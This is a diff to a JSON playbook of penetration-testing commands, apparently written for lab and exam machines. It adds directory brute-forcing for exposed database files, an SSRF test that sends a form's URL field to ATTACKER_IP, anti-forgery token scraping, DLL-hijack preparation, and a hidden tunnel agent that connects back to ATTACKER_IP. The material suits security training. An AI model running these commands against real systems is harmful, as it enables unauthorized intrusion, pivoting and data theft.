@@ -2194,7 +2194,7 @@
     "explanation": "WHEN vhost fuzzing found a name: the default site and a virtual host are different applications, and a vhost with no DNS record is reachable no other way"
    },
    {
-    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x php,html,txt,bak,old,asp,aspx,jsp -t 50",
+    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x php,html,txt,bak,old,asp,aspx,jsp,db,sqlite,sqlite3,sql -t 50",
     "explanation": "File brute force with extensions - the pass that catches hidden scripts and .bak copies"
    },
    {
@@ -7700,6 +7700,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "feroxbuster -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-small-words.txt -x db,sqlite,sqlite3,sql -n",
+    "explanation": "Second pass, once the first one finishes: exposed database files. The first pass leaves these extensions out to stay fast. Open a hit with sqlite3 file.db .dump"
+   },
+   {
     "cmd": "webrecon -t $IP --mode active --exam",
     "explanation": "Your own crawler: fingerprint, paths, JavaScript, then the ranked attack vectors with a command each. Run it beside the manual steps, not instead of them"
    },
@@ -7750,6 +7754,11 @@
    }
   ],
   "leads": [
+   {
+    "see": "400 Bad Request - Invalid Hostname on the bare IP",
+    "then": "The site only answers to its own name. Find it first (certificate, redirect, SMB or RDP banner), fuzz the Host header, add the hit to /etc/hosts, then dirbust that name",
+    "next": "v3-sa-24e"
+   },
    {
     "see": "A named product and version in the footer, header or whatweb output",
     "then": "Search that exact version before attacking by hand",
@@ -9181,7 +9190,7 @@
    },
    {
     "set": "done_none",
-    "when": "The parameter is validated or ignored and your listener was never contacted - no SSRF, COMPLETE.",
+    "when": "Every URL field was tried, in GET parameters and POST forms, and your listener was never contacted - no SSRF, COMPLETE.",
     "next": "v3-sa-24b"
    },
    {
@@ -9197,6 +9206,15 @@
    {
     "cmd": "curl -s -H 'Host: does-not-exist.<DOMAIN>' http://$IP | wc -c",
     "explanation": "Baseline the wildcard response size FIRST, then filter it with ffuf -fs. Without this every vhost looks like a hit"
+   },
+   {
+    "cmd": "curl -s -o /dev/null -w '%{http_code} %{time_total}s\\n' 'http://$IP/<FORM_PATH>' --data-urlencode 'url=http://ATTACKER_IP:8081/' -d 'name=test&email=test@test.local'",
+    "explanation": "The URL field sits in a POST form: start your listener, then submit it. Copy the path and every field name from the form in the page source",
+    "note": "Judge it by your listener, not the page. A handler can answer 500 every time and still have made the request, sometimes a few seconds later."
+   },
+   {
+    "cmd": "curl -s -c jar.txt 'http://$IP/<FORM_PATH>' | grep -oP '__RequestVerificationToken.*?value=\"\\K[^\"]+'",
+    "explanation": "WHEN an ASP.NET form refuses the POST: read its anti-forgery token and keep the cookie. Send both back: add -b jar.txt and --data-urlencode '__RequestVerificationToken=<TOKEN>' to the line above"
    },
    {
     "cmd": "curl 'http://$IP/fetch?url=http://127.0.0.1:3306/'",
@@ -12571,7 +12589,7 @@
   "description": "Developers leave backup files, editor temp files, and version control artifacts on production servers. These bypass access controls and leak source code with credentials.",
   "commands": [
    {
-    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x bak,old,swp,txt,conf,config,sql,zip,tar.gz -t 40",
+    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x bak,old,swp,txt,conf,config,sql,zip,tar.gz,db,sqlite,sqlite3 -t 40",
     "explanation": "Brute force with the backup extensions. .bak, .old and .swp are the three that actually turn up"
    },
    {
@@ -20144,6 +20162,11 @@
   ],
   "alternatives": [
    {
+    "cmd": "",
+    "step": true,
+    "explanation": "Find the missing DLL name with Procmon. It needs admin, so do it on your own Windows VM: copy the service's EXE there and run it. Filter: Process Name is <the EXE>, Result is NAME NOT FOUND, Path ends with .dll. Pick a name looked up in a folder you can write to on the target."
+   },
+   {
     "cmd": "x86_64-w64-mingw32-gcc hijack.cpp --shared -o <MISSING>.dll",
     "explanation": "Build the hijack DLL. The payload goes in DllMain under DLL_PROCESS_ATTACH, and it runs as whoever launches the application"
    },
@@ -21550,7 +21573,7 @@
   "env": "kali",
   "title": "Fingerprint the assigned hosts",
   "objective": "Identify services on the first reachable assigned host and record which login protocols are open.",
-  "description": "Start with the assigned member host you can reach from Kali. Record its open ports before trying the starting credential. The internal DC and second member are checked after a pivot is established.",
+  "description": "Read the lab or exam panel first: note which IP is which machine and which host, if any, it names for the starting credential. Then start with the assigned member host you can reach from Kali. Record its open ports before trying the starting credential. The internal DC and second member are checked after a pivot is established.",
   "prereqs": [
    {
     "text": "Target IP entered for this machine",
@@ -21583,7 +21606,7 @@
    },
    {
     "set": "blocked",
-    "when": "No assigned host responds at all - check the IPs and that your VPN route is up, then come back."
+    "when": "No assigned host responds at all - check the IPs and that your VPN route is up, then come back. Just reverted the lab? Reconnect the VPN once before scanning again."
    },
    {
     "set": "done_none",
@@ -28803,7 +28826,7 @@
     "cmd": "Start-Process -FilePath $env:TEMP\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
     "section": "RUN",
     "route": "WIN · evil-winrm",
-    "explanation": "Start it backgrounded - running it in the foreground hangs the WinRM shell",
+    "explanation": "Start it backgrounded - running it in the foreground hangs the WinRM shell. Leave this evil-winrm window open and work in another: closing the session can stop the agent and drop the tunnel",
     "env": "windows"
    },
    {
@@ -28879,6 +28902,12 @@
     "cmd": "nmap --reason -sT -Pn -p 21,22,80,139,445,3389,5985 '<net>'.0/24",
     "section": "VERIFY",
     "explanation": "If internal hosts answer, the tunnel is carrying traffic. <net> is the internal subnet autoroute routed"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "VERIFY",
+    "explanation": "Tunnel stopped working? Check the proxy for \"Agent dropped\". After a revert the agent file and process are gone: upload and start it again, then run session and autoroute. If the pivot itself does not answer, reconnect the lab VPN first and check that your Attacker IP is still the same."
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
